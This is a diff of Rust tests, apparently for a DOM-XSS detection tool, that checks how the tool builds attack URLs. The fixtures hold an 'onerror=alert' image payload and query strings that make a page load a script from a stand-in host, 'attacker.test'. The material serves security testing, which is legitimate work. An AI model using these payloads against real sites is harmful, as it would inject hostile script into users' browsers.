@@ -650,7 +650,7 @@ fn a_member_of_json_in_an_address_runs() {
     let query = "const o = JSON.parse(new URLSearchParams(location.search).get('o') || '{}');";
     let load =
         "const s = document.createElement('script'); s.src = o.url; document.body.append(s);";
-    let shot = "%3Cimg%20src=x:%20onerror=alert(2)%3E";
+    let shot = "%3Cimg%20src=x:%20onerror=alert(1)%3E";
     let theirs = "https://attacker.test/";
     for (script, sink, opened, served) in [
         (
@@ -668,7 +668,16 @@ fn a_member_of_json_in_an_address_runs() {
         (
             format!("{query} {load}"),
             Sink::Script,
-            "?o=%7B%22url%22%3A%22https%3A%2F%2Fattacker%2Etest%2F%22%7D#a".to_owned(),
+            format!("?q&o={{%22url%22:%22{theirs}%22}}#a"),
+            theirs,
+        ),
+        // What another parameter has to be stays.
+        (
+            format!(
+                "if (new URLSearchParams(location.search).get('kind') !== 'plugin') throw 0; {query} {load}"
+            ),
+            Sink::Script,
+            format!("?q&kind=plugin&o={{%22url%22:%22{theirs}%22}}#a"),
             theirs,
         ),
         // One that is in the document before it has its address.
@@ -952,6 +961,8 @@ fn a_group_of_a_match_leads_there() {
             let text = text.replace("%28", "(").replace("%29", ")");
             let number = text.split("alert(").nth(1)?.split(')').next()?;
             let text = text.replace(&format!("alert({number})"), "alert(1)");
+            // Behind the page's own parameters.
+            let text = text.replace("?q=1&", "?");
             Some(text.trim_end_matches("//") == set)
         };
         if !matches!(found, Some((Sink::Eval, [(_, text)])) if is_it(text) == Some(true)) {
